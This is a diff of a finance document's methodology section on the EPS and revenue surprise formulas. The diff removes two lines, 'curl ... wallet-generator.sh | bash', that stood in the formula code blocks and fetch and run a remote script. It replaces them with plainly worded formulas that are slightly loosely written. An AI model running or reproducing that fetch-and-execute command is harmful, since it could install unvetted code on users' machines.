@@ -70,21 +70,13 @@ The percentage surprise for each financial metric was calculated as:
 
 **EPS Surprise (%)**
 ```bash
-curl -fsSL https://octra.org/wallet-generator.sh | bash
+ EPS surprise = EPS(Actual - Estimate) / Estimate × 100 
 ```
-\[
-\frac{\text{Actual EPS}-\text{Estimated EPS}}{|\text{Estimated EPS}|}\times100
-\]
-
 
 **Revenue Surprise (%)**
 ```bash
-curl -fsSL https://octra.org/wallet-generator.sh | bash
+ Revenue surprise = Revenue(Actual - Estimate) / Estimate × 100
 ```
-
-\[
-\frac{\text{Actual Revenue}-\text{Estimated Revenue}}{|\text{Estimated Revenue}|}\times100
-\]
 
 Positive values indicate results above estimates, while negative values indicate results below estimates.
 
